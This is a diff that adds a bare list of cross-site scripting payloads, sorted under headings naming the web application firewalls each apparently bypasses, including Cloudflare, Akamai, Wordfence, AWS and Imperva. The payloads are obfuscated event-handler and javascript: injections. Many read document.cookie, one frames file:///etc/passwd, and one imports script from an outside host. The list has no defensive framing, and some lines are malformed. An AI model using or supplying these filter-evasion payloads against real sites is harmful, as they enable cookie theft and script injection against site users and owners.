@@ -1,0 +1,219 @@
+--------------------- cloudfare----------------------------------------------------
+</table><img src=x onerror=alert(1);>
+
+</table><svg onload=alert`1`>
+
+</table><iframe id=XSS / /onload=alert(/XSS/)></iframe>
+
+</table><iframe id=XSS / /src=file:///etc/passwd></iframe>
+
+</table><iframe id=XSS / /onload=alert(document.cookie)></iframe>
+
+</span><svg onload=alert'1'/>
+
+
+Set.constructor`alert(14)```;
+Function('ale'+'rt(1)')();
+new Function`alert`6``;
+setTimeout('ale'+'rt(2)');
+setInterval('ale'+'rt(10)');
+Set.constructor`alert(14)```;
+Set.constructor('ale'+'rt(13)')();
+
+
+</p><img src=x/On/OnLoAd%3d>
+javascript:;
+</table><svg onload=prompt%26%2300000000401)>
+</table><svg onload=prompt%26%230000000040document.domain)>
+</table><iframe id=XSS / /onload=alert%26%230000000040/XSS/)></iframe>
+</table><img src=x%20 onerror%3dalert%26%230000000040document.domain)>
+%2Bself[%2F*foo*%2F'alert'%2F*bar*%2F](self[%2F*foo*%2F'document'%2F*bar*%2F]['domain'])%2F%2F
+<fieldset//%00//onsite OnMoUsEoVeR=\u0061\u006C\u0065\u0072\u0074/AAAA/>
+"><sVg/OnLuFy="X=y"oNloaD=;1^confirm(1)>/``^1//
+jaVasCript:/*-/*`/*\`/*'/*"/**/%26%230000000040/* */oNcliCk=alert%26%230000000040) )//%0D%0A%0d%0a//</stYle/</titLe/</teXtarEa/</scRipt/--!>\x3csVg/<sVg/oNloAd=alert%26%230000000040)//>\x3e
+</table><sVg/OnLuFy="X=y"oNloaD=;1^confirm(1)>/``^1//
+"><sc<>ript><onxXxxXXxXXXxx=()%20autofoco%20onmouseover=alert(document.cookie)></scr<>ipt>
+<fieldset//%00//onsite OnMoUsEoVeR=\u0061\u006C\u0065\u0072\u0074/AAAA/>
+<input type="text" value=`` <div/autofocus/onfo<!--esi-->cus='a<!--esi-->lert("XSS")’>X</div> 
+XSS"><html><select %00 onControl onpointerenter=prompt(domain) hello>
+"/><sVg/OnLuFy='X=y'oNmouseover=;1^confirm(document.cookie)>/``^1//
+
+"/><sVg/OnLuFy='X=y'oNload=;1^confirm(document.cookie)>/``^1//
+
+"><img%20src=x%20onload=prompt%26%2300000000000000000040;document.cookie%26%2300000000000000000041; (Nov 2023)
+%22%3e%3Cimg%20src%3Dx%20onload%3Dprompt%26%2300000000000000000040;document.cookie%26%2300000000000000000041; 
+"/><sVg/OnLuFy='X=y'oNmouseover=;1^confirm(document.cookie)>/``^1//
+
+
+"/><sVg/OnLuFy='X=y'oNload=;1^confirm(document.cookie)>/``^1//
+
+"/////%22%2F%3EsVg%2FOnLuFy%3D'X%3Dy'oNmouseover%3D;1^confirm(document.cookie)>%2F``^1%2F%2F
+&#34;&gt;&lt;track/onerror=&#x27;confirm\%601\%60&#x27;&gt; 
+%22%2F%3E%3CSVG/oNlY=1%20ONlOAD=confirm(document.domain)%3E 
+
+
+
+
+%3C/%3E+"+<a+HREF='%26%237javascrip%26%239t:alert%26lpar;document.domain)'> 
+
+$quot
+%253CSVG/oNlY=1%20ONlOAD=confirm(document.domain)%253E 
+\"/><SVG/oNlY=1%20ONlOAD=confirm(document.domain)%3E
+%22%3E%3Ctrack/onerror=&#x27;confirm\%601\%60&#x27;%3E
+
+%22%3e%3e%22%20%3e%3c%2fimg%20src%3Dx%20onload%3Dprompt%26%2300000000000000000040;document.cookie%26%2300000000000000000041;
+<img src=x onVector=X-Vector onerror=alert(document.cookie)>************
+"/><svgononload=( alert )( document.domain )>********************
+"/><svgononload=( alert )( document.domain )>
+\u0022\u002f\u003e\u003cSvg Only=1 OnLoad=confirm(1)\u003e
+
+%22%3e%3e%22%20%3e%3c%2fplaintext%3e%3c%2f%7c%20%3e%3cplaintext/onmouseover=alert(document.cookie)%3epentest'%2d%2d
+
+"/><img src=x onVector=X-Vector onerror=alert(document.cookie)>
+test('"/><img src=x onVector=X-Vector onerror=alert(document.cookie)>')@gmail.com
+<sVg/onLy=1 onLoaD=confirm(1)//
+
+<Svg Only=1 Onload=Confirm(1)>"/***/Script>Alert(1)<Img Only=1 Onload=Confirm(Documen.Domain)>)Onload=Prompprompt)Ot/href<Value''"Svg Only=Prompt()<"/value
+<fieldset//%00//onsite OnMoUsEoVeR=\u0061\u006C\u0065\u0072\u0074/AAAA/>
+
+<dETAILS%0aopen%0aonToGgle%0a%3d%0aa%3dprompt,a(origin)%20x>
+
+----------------------------------fortiguard bypass---------------------------------------
+
+
+';alert('XSS');// 
+
+
+==================================================================================
+-------------------------------------------Akamai bypass---------------------------------------------------------
+ <A %252F=""Href= JavaScript:k='a',top[k%2B'lert'](1)> 
+ 1'"><A HRef=\" AutoFocus OnFocus=top/**/?.['ale'%2B'rt'](1)> 
+"><a nope="%26quot;x%26quot;"onmouseover="Reflect.get(frames,'ale'+'rt')(Reflect.get(document,'coo'+'kie'))"> 
+
+	"><a/\test="%26quot;x%26quot;"%20onkeyup='["ale"%2B"rt"](1)'>Click 
+	"><a/\test="%26quot;x%26quot;"ondrag="" draggable="true">Click   
+"><a/\test="%26quot;x%26quot;" href="https://google.com">Click me 
+"><a/\test="%26quot;x%26quot;"%20onmouseover=window[%27al%27%2B%27er%27%2B([%27t%27,%27b%27,%27c%27][0])](document[%27cooki%27%2B(['e','c','z'][0])]);%22>Click
+x"><a%250donload%3D"window%5B%27alert%27%5D(location[%27hostname%27])">asas 
+
+"\%0A74Svg/On%0ALoad=alert%25%0A26lpar;1%25%0A26rpar;>" 
+---------------------------------------------------------------------------------------------------------
+
+
+---------------------------------------shadow daemon zecure bypass--------------------------------------
+
+ 1'"><A HRef=\" AutoFocus OnFocus=top/**/?.['ale'%2B'rt'](1)> 
+ 
+-----------------------------------------------------------------------------------------------------
+
+
+
+
+------------------------------------------------Word fence bypass-------------------------------------------------
+
+test">x%253Csvg%2520onload=alert%26%230000000040"1")%253E
+test\">x&lt;svg&gt;onload=alert%26%230000000040"1")&gt;
+test">x&#3C;svg onload=prompt%26%230000000040document.domain)&#3E;
+------------------------------------------------------------------------------------
+
+-------------------------------prophaze--------------------------------------------------
+
+"/><img src=x onVector=X-Vector onerror=alert(document.cookie)> 
+ 1'"><A HRef=\" AutoFocus OnFocus=top/**/?.['ale'%2B'rt'](1)>11</A> 
+
+ var a="ale";var b="rt";var c="()";decodeURI("<button popovertarget=x>Click me </button><lucky onbeforetoggle="+a+b+c" popover id=x>lucky</lucky> 
+---------------------------------------------------------------
+
+---------------------------------------------------Cloud font bypass----------------------------------------------------------------------------------------------------------
+
+<--`<img%2fsrc%3d` onerror%3dalert(document.domain)> --!>
+<!<script>alert(1)</script>
+
+\">%0D%0A%0D%0A<x '=\"foo\"><x foo='><img src=x onerror=javascript:alert(`cloudfrontbypass`)//'>
+<input ng-focus=$event.view.alert('XSS')>
+">%0D%0A%0D%0A<x '="foo"><x foo='><img src=x onerror=javascript:alert(`XSS`)//'>
+{alert('lawda_lehsun')}
+"><sc<>ript><onxXxxXXxXXXxx=()%20autofoco%20onmouseover=alert("HEJAP ZAIRY AL-SHARIF")></scr<>ipt> 
+
+</a>">>" ></plaintext ></| ><plaintext/onmouseover=prompt(1) >Tryharder'--
+
+
+"><--<img+src= "><svg/onload+alert(document.domain)>> --!> 
+
+
+-------------------------------AWS bypass-----------------------------------------------------
+
+'><sVg/OnLuFy='X=y'oNloaD=;1^confirm(1)>/``^1//
+****<</div>script</div>>alert()<</div>/script</div>>
+Set.constructor`alert\x28document.domain\x29
+
+'-setTimeout`prompt\u0028document.domain\u0029`-'
+\"><iframe/onload=alert(1)//
+" onm<>ouseover="ale<>rt(1)
+";confirm`1`//
+"/><svg onauxclick=&#x63&#x6F&#x5C&#x75&#x30&#x30&#x36&#x65&#x66&#x69&#x72&#x6D(\\1\\)>
+';u0061=alert;1%u0061(document.domain);//
+
+</a>">>" ></plaintext ></| ><plaintext/onmouseover=alert(document.cookie) >pentest'--
+
+">>" ><script>alert(document.cookie)</script>
+
+">>"/><svg+svg+svg\/\/On+OnLoAd=confirm(1)>
+
+">>" ></plaintext ></| ><plaintext/onLoad=alert(document.cookie) >pentest'--
+
+"/><svg onauxclick=&#x63&#x6F&#x5C&#x75&#x30&#x30&#x36&#x65&#x66&#x69&#x72&#x6D(\\1\\)>
+
+">>" ></svg></|><svg+svg+svg\/\/On+OnLoAd=confirm(1)>
+
+
+--------------------- Other WAF byass-----------------------------
+
+<xssBypass/onpointermove=(confirm)(1)>move
+<svg><script xlink:href="{ASCII}data:,alert(1)"></script></svg>
+<img src=1 onerror="a:b:c:d:alert(1)">
+<a/href="sd%0A%0D:alert()">
+<svg onx=() onload=(confirm)(1)>
+<object/data=javascript:alert()>
+<svg onload=alert("")>
+<lol/onauxclick=[0].some(alert)>click
+<svG/x=">"/oNloaD=confirm()// **************
+<img+src+onerror=%26emsp;prompt`${document.domain}`>
+"/><img src onerror=%26emsp;prompt`${document.domain}`>
+
+\\x22\\x2F\\x3e\\x3c Svg Only=1 OnLoad=confirm(1)\\x2F
+
+%22svG/x="%2f"/oNloaD=confirm()// 
+&quot;/&gt;&lt;svG/x=">"/oNloaD=confirm()//
+
+<xss<script>>&28;prompt();&28;<</script>/xss>
+%ff<!---><svg/onload=top[/al/.source+/ert/.source]&lpar;)>
+"/><svg+svg+svg\/\/On+OnLoAd=confirm(1)>
+
+<embed><embed src="jav&Tab;ascript:al&Tab;ert()"
+<a onmouseover=alert(document.cookie)>x</a>
+<img src=x onmouseover="alert(document.cookie)">
+"/><img src=x onerror=prompt%26%2300000000401)/>
+
+"/><img src=x onerror="javascript:alert(1)"/>
+<img/src/onerror="window[al`+/e/[ex+`ec']'e+rt'](2)">
+<img/src/onerror="document['default'+'View']['al +/e/[ex+ec ]e`+'rt ](3)">
+ <img/src/onerror="this.ownerDocument.defaultView['\u0061lert'](4)">
+
+
+------------------------Cloud Font-------------------------------------
+
+<--`<img%2fsrc%3d` onerror%3dalert(document.domain)> --!>
+
+">%0D%0A%0D%0A<x '="foo"><x foo='><img src=x onerror=javascript:alert(`cloudfrontbypass`)//'
+"><--<img+src= "><svg/onload+alert(document.domain)>> --!>
+">'><details/open/ontoggle=confirm(document.cookie)>  
+6'%22()%26%25%22%3E%3Csvg/onload=prompt(1)%3E/
+&quot;&gt;&lt;img src=x onerror=confirm(1);&gt;
+
+
+------------------------------- imperva WAF bypass-----------------------
+
+"/><A HRef=//X55.is AutoFocus %26%2362 OnFocus%0C=import(href)>
+
+<img/src/onerror="(function(x){this[x+`ert'](1)})'al'">
